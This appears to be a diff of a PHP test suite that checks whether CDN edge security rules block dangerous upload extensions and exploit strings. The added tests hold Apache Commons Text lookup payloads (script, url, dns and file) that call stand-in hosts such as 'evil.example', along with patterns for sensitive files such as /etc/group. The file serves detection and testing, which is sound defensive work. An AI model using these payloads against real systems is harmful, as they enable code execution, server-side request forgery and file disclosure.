@@ -749,6 +749,8 @@ ext_check('CDN 边缘上传规则扩展拦截 pht/phps/jspf/war/shtml/cer 与 ph
 	&& preg_match($cdnUploadRe, 'shell.war') === 1
 	&& preg_match($cdnUploadRe, 'shell.shtml') === 1
 	&& preg_match($cdnUploadRe, 'shell.cer') === 1
+	&& preg_match($cdnUploadRe, 'shell.cfm') === 1
+	&& preg_match($cdnUploadRe, 'shell.cfc') === 1
 	&& preg_match($cdnUploadRe, 'php.ini') === 1
 	&& preg_match($cdnUploadRe, '.vimrc') === 1
 	&& preg_match($cdnUploadRe, '.env') === 1
@@ -775,6 +777,12 @@ ext_check('CDN 边缘上传规则扩展拦截 pht/phps/jspf/war/shtml/cer 与 ph
 		&& strpos($cdnReqAuth['models']['acl_file_ext']['v'], 'css|js') !== false
 		&& intval($cdnReqAuth['models']['mark_flag']['no_cache']) === 1
 		&& intval($cdnReqAuth['models']['mark_flag']['no_disk_cache']) === 1);
+	ext_check('CDN 动态缓存绕过静态白名单覆盖现代媒体字体',
+		is_array($cdnReqAuth) && isset($cdnReqAuth['models']['acl_file_ext']['v'])
+		&& strpos($cdnReqAuth['models']['acl_file_ext']['v'], 'avif') !== false
+		&& strpos($cdnReqAuth['models']['acl_file_ext']['v'], 'webm') !== false
+		&& strpos($cdnReqAuth['models']['acl_file_ext']['v'], 'mp4') !== false
+		&& strpos($cdnReqAuth['models']['acl_file_ext']['v'], 'otf') !== false);
 	$cdnExploitParam = isset($edgeChains['secpreset_cdn_exploit_param_v1']) ? $edgeChains['secpreset_cdn_exploit_param_v1'] : null;
 	$cdnExploitPath = isset($edgeChains['secpreset_cdn_exploit_path_v1']) ? $edgeChains['secpreset_cdn_exploit_path_v1'] : null;
 	$cdnExploitCookie = isset($edgeChains['secpreset_cdn_exploit_cookie_v1']) ? $edgeChains['secpreset_cdn_exploit_cookie_v1'] : null;
@@ -951,6 +959,13 @@ ext_check('CDN 漏洞利用规则同步覆盖 dns:// JNDI/SSRF 协议',
 ext_check('CDN 漏洞利用规则同步覆盖 /etc/group 敏感文件',
 	$cdnExploitVal !== ''
 	&& preg_match($cdnExploitRe, '/etc/group') === 1
+	&& preg_match($cdnExploitRe, 'normal-value') === 0);
+ext_check('CDN 漏洞利用规则同步覆盖 Commons Text script/url/dns/file Lookup',
+	$cdnExploitVal !== ''
+	&& preg_match($cdnExploitRe, '${script:javascript:java.lang.System.exit(1)}') === 1
+	&& preg_match($cdnExploitRe, '${url:UTF-8:http://evil/a}') === 1
+	&& preg_match($cdnExploitRe, '${dns:address|evil.example}') === 1
+	&& preg_match($cdnExploitRe, '${file:UTF-8:/tmp/x}') === 1
 	&& preg_match($cdnExploitRe, 'normal-value') === 0);
 	$respMount = null;
 	$respTable = false;
